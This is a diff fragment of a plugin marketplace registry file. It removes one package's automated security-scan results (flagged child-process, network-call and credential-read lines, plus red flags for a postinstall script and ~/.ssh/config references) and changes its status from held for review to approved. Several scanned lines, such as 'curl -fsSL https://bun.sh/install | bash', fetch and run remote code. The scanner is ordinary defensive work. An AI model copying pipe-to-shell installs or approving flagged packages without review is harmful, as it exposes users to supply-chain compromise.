-            "literal-ip:package/packages/shared-skills/skills/ulw-research/scripts/placeholder.mjs — L3: …fixes from CLAIM_KINDS (V, D, A) precede any one pointer: {{D:F12:label:value}}, {{V:Q7:label:lead=18}}.",
-            "child-process:package/postinstall.mjs — L68: const result = require(\"child_process\").execSync(\"opencode --version\", {",
-            "network-call:package/packages/omo-codex/plugin/skills/ulw-research/scripts/source-commands.mjs — L76: response = await fetch(url, { signal: AbortSignal.timeout(FETCH_TIMEOUT_MS) })",
-            "child-process:package/packages/omo-codex/plugin/skills/ulw-research/scripts/source-commands.mjs — L14: import { spawnSync } from \"node:child_process\"",
-            "network-call:package/packages/shared-skills/skills/ulw-research/scripts/source-commands.mjs — L76: response = await fetch(url, { signal: AbortSignal.timeout(FETCH_TIMEOUT_MS) })",
-            "child-process:package/packages/shared-skills/skills/ulw-research/scripts/source-commands.mjs — L14: import { spawnSync } from \"node:child_process\"",
-            "child-process:package/packages/omo-codex/plugin/components/teammode/skills/teammode/scripts/team-worktree.mjs — L3: // Shells out to `git` through node:child_process so the leader never hand-runs worktree or",
-            "child-process:package/packages/omo-codex/plugin/skills/teammode/scripts/team-worktree.mjs — L3: // Shells out to `git` through node:child_process so the leader never hand-runs worktree or",
-            "child-process:package/packages/omo-codex/plugin/components/lsp/scripts/test.mjs — L2: import { spawnSync } from \"node:child_process\";",
-            "child-process:package/script/qa/web-terminal-visual-qa.mjs — L126: const proc = pty.spawn(process.env.SHELL || \"bash\", [\"-lc\", args.command], {",
-            "child-process:package/script/qa/xterm-live-terminal.mjs — L213: ptyProc = pty.spawn(process.env.SHELL || \"bash\", [\"-lc\", command], {",
-            "network-call:package/.agents/skills/codex-qa/scripts/lib/common.sh — L166: if curl -s -X POST \"http://127.0.0.1:$MOCK_PORT/v1/responses\" -d '{}' 2>/dev/null | grep…",
-            "network-call:package/.agents/skills/opencode-qa/scripts/lib/common.sh — L14: …cleanup runs on EXIT and tears down servers, tmux sessions, curl",
-            "network-call:package/packages/omo-codex/plugin/skills/ast-grep/install.sh — L188: command -v curl >/dev/null 2>&1 || command -v wget >/dev/null 2>&1 || {",
-            "network-call:package/packages/shared-skills/skills/ast-grep/install.sh — L188: command -v curl >/dev/null 2>&1 || command -v wget >/dev/null 2>&1 || {",
-            "child-process:package/.agents/skills/codex-qa/scripts/lsp-e2e.sh — L165: import { spawn } from \"node:child_process\";",
-            "network-call:package/.agents/skills/opencode-qa/scripts/lsp-e2e.sh — L1500: curl -sS -o /dev/null \\",
-            "child-process:package/.agents/skills/opencode-qa/scripts/lsp-e2e.sh — L166: import { spawn } from \"node:child_process\";",
-            "network-call:package/.agents/skills/opencode-qa/scripts/serve-wake-split-probe.sh — L149: if curl -sf \"http://127.0.0.1:${FAKE_SERVER_PORT}/health\" >/dev/null 2>&1; then",
-            "network-call:package/.agents/skills/opencode-qa/scripts/server-smoke.sh — L20: oqa_require opencode curl jq || return 1",
-            "network-call:package/packages/omo-codex/plugin/skills/data-scientist/scripts/setup-uv.sh — L38: if command -v curl >/dev/null 2>&1; then",
-            "network-call:package/packages/shared-skills/skills/data-scientist/scripts/setup-uv.sh — L38: if command -v curl >/dev/null 2>&1; then",
-            "network-call:package/.agents/skills/opencode-qa/scripts/sse-hook-probe.sh — L17: #                              curl -X POST -u opencode:$PASS \\",
-            "child-process:package/packages/lsp-core/src/lsp/bun-project-checks.ts — L1: import { spawn } from \"node:child_process\"",
-            "child-process:package/dist/shared/bun-spawn-shim.d.ts — L1: …createNodeSpawnOptions, createNodeSpawnSyncOptions, spawn, spawnSync, type SpawnedProcess, type SpawnOptions, type SpawnSyncResult, } from \"@oh-my-o…",
-            "child-process:package/packages/omo-codex/plugin/components/lsp/src/cli.ts — L2: import { spawn } from \"node:child_process\";",
-            "network-call:package/packages/omo-codex/plugin/components/ultrawork/src/directive-content.ts — L4: …e artifact.\\n\\n  1. HTTP call — hit the live endpoint with `curl -i` (or an\\n     HTTP client from js eval); capture status line + headers +\\n…",
-            "network-call:package/packages/omo-codex/plugin/skills/github/scripts/src/discussion-list.ts — L28: const conn = await fetch(Math.min(100, limit - items.length), cursor);",
-            "network-call:package/packages/shared-skills/skills/github/scripts/src/discussion-list.ts — L28: const conn = await fetch(Math.min(100, limit - items.length), cursor);",
-            "child-process:package/packages/lsp-daemon/dist/ensure-daemon.d.ts — L1: import { type ChildProcess, type SpawnOptions } from \"node:child_process\";",
-            "network-call:package/packages/omo-codex/plugin/skills/github/scripts/src/env.ts — L127: fetch: (url, init) => fetch(url, init),",
-            "credential-read:package/packages/omo-codex/plugin/skills/github/scripts/src/env.ts — L110: …or no scheme), an scp-style remote (any host alias, since ~/.ssh/config can map one",
-            "child-process:package/packages/omo-codex/plugin/skills/github/scripts/src/env.ts — L12: const proc = Bun.spawn([...cmd], {",
-            "network-call:package/packages/shared-skills/skills/github/scripts/src/env.ts — L127: fetch: (url, init) => fetch(url, init),",
-            "credential-read:package/packages/shared-skills/skills/github/scripts/src/env.ts — L110: …or no scheme), an scp-style remote (any host alias, since ~/.ssh/config can map one",
-            "child-process:package/packages/shared-skills/skills/github/scripts/src/env.ts — L12: const proc = Bun.spawn([...cmd], {",
-            "child-process:package/packages/omo-codex/plugin/components/bootstrap/src/hook.ts — L1: import { spawn } from \"node:child_process\"",
-            "child-process:package/packages/omo-codex/plugin/skills/programming/scripts/typescript/mutation-proof.ts — L61: const child = Bun.spawn([...command], { cwd, stdin: \"ignore\", stdout: \"pipe\", stderr: \"pipe\" })",
-            "child-process:package/packages/shared-skills/skills/programming/scripts/typescript/mutation-proof.ts — L61: const child = Bun.spawn([...command], { cwd, stdin: \"ignore\", stdout: \"pipe\", stderr: \"pipe\" })",
-            "network-call:package/packages/omo-codex/plugin/skills/programming/scripts/go/new-project.ts — L8: * 1. Install Bun: curl -fsSL https://bun.sh/install | bash",
-            "network-call:package/packages/omo-codex/plugin/skills/programming/scripts/python/new-project.ts — L6: * 1. Install Bun: curl -fsSL https://bun.sh/install | bash",
-            "network-call:package/packages/omo-codex/plugin/skills/programming/scripts/rust/new-project.ts — L8: * 1. Install Bun:  curl -fsSL https://bun.sh/install | bash",
-            "network-call:package/packages/omo-codex/plugin/skills/programming/scripts/typescript/new-project.ts — L6: * 1. Install Bun: curl -fsSL https://bun.sh/install | bash",
-            "network-call:package/packages/shared-skills/skills/programming/scripts/go/new-project.ts — L8: * 1. Install Bun: curl -fsSL https://bun.sh/install | bash",
-            "network-call:package/packages/shared-skills/skills/programming/scripts/python/new-project.ts — L6: * 1. Install Bun: curl -fsSL https://bun.sh/install | bash",
-            "network-call:package/packages/shared-skills/skills/programming/scripts/rust/new-project.ts — L8: * 1. Install Bun:  curl -fsSL https://bun.sh/install | bash",
-            "network-call:package/packages/shared-skills/skills/programming/scripts/typescript/new-project.ts — L6: * 1. Install Bun: curl -fsSL https://bun.sh/install | bash",
-            "network-call:package/packages/omo-codex/plugin/skills/programming/scripts/python/new-script.ts — L8: * 1. Install Bun: curl -fsSL https://bun.sh/install | bash",
-            "network-call:package/packages/shared-skills/skills/programming/scripts/python/new-script.ts — L8: * 1. Install Bun: curl -fsSL https://bun.sh/install | bash",
-            "child-process:package/packages/omo-codex/plugin/skills/coding-agent-sessions/scripts/src/sources/opencode.ts — L47: const result = await exec([\"opencode\", ...args], OPENCODE_TIMEOUT_MS)",
-            "child-process:package/packages/shared-skills/skills/coding-agent-sessions/scripts/src/sources/opencode.ts — L47: const result = await exec([\"opencode\", ...args], OPENCODE_TIMEOUT_MS)",
-            "child-process:package/packages/lsp-core/src/lsp/process.ts — L1: import { type ChildProcess, spawn, spawnSync } from \"node:child_process\"",
-            "child-process:package/packages/omo-codex/plugin/components/bootstrap/src/provision.ts — L1: import { execFile } from \"node:child_process\"",
-            "child-process:package/packages/omo-codex/plugin/skills/programming/scripts/shared/run-tool.ts — L3: import { spawnSync } from \"node:child_process\"",
-            "child-process:package/packages/shared-skills/skills/programming/scripts/shared/run-tool.ts — L3: import { spawnSync } from \"node:child_process\"",
-            "child-process:package/packages/omo-codex/plugin/components/comment-checker/src/runner.ts — L1: import { spawn } from \"node:child_process\";",
-            "child-process:package/packages/omo-codex/plugin/skills/coding-agent-sessions/scripts/src/runtime.ts — L18: const child = Bun.spawn([binary, ...args], { stdout: \"pipe\", stderr: \"ignore\", timeout: timeoutMs })",
-            "child-process:package/packages/shared-skills/skills/coding-agent-sessions/scripts/src/runtime.ts — L18: const child = Bun.spawn([binary, ...args], { stdout: \"pipe\", stderr: \"ignore\", timeout: timeoutMs })",
-            "child-process:package/dist/shared/spawn-with-windows-hide.d.ts — L1: import { type ChildProcess } from \"node:child_process\";",
-            "network-call:package/dist/hooks/atlas/system-reminder-templates.d.ts — L4: …lpful, edge inputs handled.\\n- **API/Backend**: `Bash` with curl - hit the endpoint, check response body, send malformed input. Verify: returns 2…",
-            "network-call:package/packages/omo-codex/plugin/skills/github/scripts/src/transfer.ts — L31: const blob = await deps.fetch(location, { method: \"GET\" });",
-            "network-call:package/packages/shared-skills/skills/github/scripts/src/transfer.ts — L31: const blob = await deps.fetch(location, { method: \"GET\" });",
-            "network-call:package/packages/omo-codex/plugin/skills/github/scripts/src/wire.ts — L102: res = await deps.fetch(at.href, {",
-            "network-call:package/packages/shared-skills/skills/github/scripts/src/wire.ts — L102: res = await deps.fetch(at.href, {"
-          ],
-          "redFlags": [
-            "lifecycle-script:package/package.json — L158: \"postinstall\": \"node postinstall.mjs\",",
-            "credential-read:package/packages/omo-codex/plugin/skills/github/scripts/src/env.ts — L110: …or no scheme), an scp-style remote (any host alias, since ~/.ssh/config can map one",
-            "credential-read:package/packages/shared-skills/skills/github/scripts/src/env.ts — L110: …or no scheme), an scp-style remote (any host alias, since ~/.ssh/config can map one"
-          ],
-          "pluginModule": true,
-          "skillPayload": true
-        },
-        "verification": {
-          "status": "verified",
-          "level": "interactive",
-          "opencodeVersion": "2.5.1",
-          "verifiedAt": "2026-12-16T17:46:17.862Z",
-          "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/49863053767/job/153653153227",
-          "integrity": "sha512-yc4e/YJ9B6ETONpSNX2hsADXxHUrbLyQ8tcDYjiucMdAolpyHsjLZ11QL5TCWrj3u0eGtiCnuf6nVDSP7uie5w==",
-          "harnessGen": 6
-        },
-        "features": [
-          "server",
-          "tui"
-        ],
-        "compat": {},
-        "contains": [
-          "plugin",
-          "skill"
-        ],
-        "integrity": "sha512-yc4e/YJ9B6ETONpSNX2hsADXxHUrbLyQ8tcDYjiucMdAolpyHsjLZ11QL5TCWrj3u0eGtiCnuf6nVDSP7uie5w==",
-        "publishedAt": "2026-12-16T16:18:39.465Z",
-        "reason": "awaiting-review",
-        "heldAt": "2026-12-16T17:09:58.001Z"
-      }
+      "approval": "approved"
     },
     {
       "name": "oh-my-opencode-kikokikok",
